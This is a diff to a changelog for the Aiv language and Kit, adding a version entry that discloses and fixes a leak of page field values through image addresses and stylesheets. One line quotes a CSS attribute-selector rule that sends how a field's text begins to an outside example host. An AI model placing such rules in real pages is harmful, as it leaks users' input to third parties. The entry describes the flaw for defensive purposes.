@@ -20,6 +20,20 @@ This is the canonical version history for the language, compiler, Kit and runtim
 
 - A program with pages is packed faster, because the Kit compiles its own modules at the same time and `aiv/html` only once. `aivk check` of a program with pages takes 0.01 seconds longer.
 
+## 0.3.0-dev.42
+
+A page shows only the images of its own site, unless the contract of the pages lists another one. So a program can no longer send a field, in the address of an image, to a site that the contract does not list. A listed site still learns whatever the program writes into the address. In 0.3.0-dev.40 and 0.3.0-dev.41 a program could send it to any site: a browser asks for an image as soon as somebody opens the page, and the other site got the address with everything that the program had written into it. A study of the security of Aiv found this on 27 December 2026, and a second leak through a stylesheet. AI agents wrote the repair. The agent that leads the security work read the whole change. It opened a page with such an image in a browser, with a second server as the other site. Built with 0.3.0-dev.40, the page sent the field to that server. Built with the repair, it sent nothing. Nobody outside the project has reviewed this version.
+
+- A page shows the images and icons of its own site, and of another site only if the contract of the pages lists it in `img`, as in `aivk form pages/sitemap img+=https://pictures.example`. The policy that the host sends with each page tells the browser so. It holds for an address that comes from data too.
+
+- `aivk check` refuses an image of another site in the source with `H008` and names both repairs: the file in `static/`, or the command that lists the site. `aivk judge` and `aivk walk` name an image of another site whose address comes from data. `aivk build` refuses one in a page that it writes as a file, because a host of files sends no policy.
+
+- A stylesheet names only files of `static/`: no other site, no `data:`, and nothing that the Kit cannot tell. A rule such as `input[value^="B"] { background: url("https://other.example/B.png") }` told another site how the text of a field begins. The Kit now reads a stylesheet as the tokens of CSS. Until now it looked for the letters `url(` and missed other spellings.
+
+- The host sends `X-DNS-Prefetch-Control`, which asks a browser not to look up the names of the sites in the links of a page before somebody presses one. Nobody has tried in a browser whether it obeys.
+
+- A project whose source holds the address of an image of another site no longer passes `aivk check`. Put the file in `static/`, or list the site in the contract, which takes `https://` addresses only. A stylesheet that takes a font or an image from another site is refused: put the file in `static/`.
+
 ## 0.3.0-dev.41
 
 A page is written with named parts, one chain on each line, so that no line ends in a run of closing brackets. A build writes the names and the rows by itself, and says what it rewrote. The Kit also helps with a bracket that is missing or wrong. The HTML of a page is the same as before. An AI agent wrote this version. The agent that leads the work wrote nested views by hand and read what a build made of them, and one AI reader that had not written the text read the guide once. Nobody outside the project has reviewed this version.
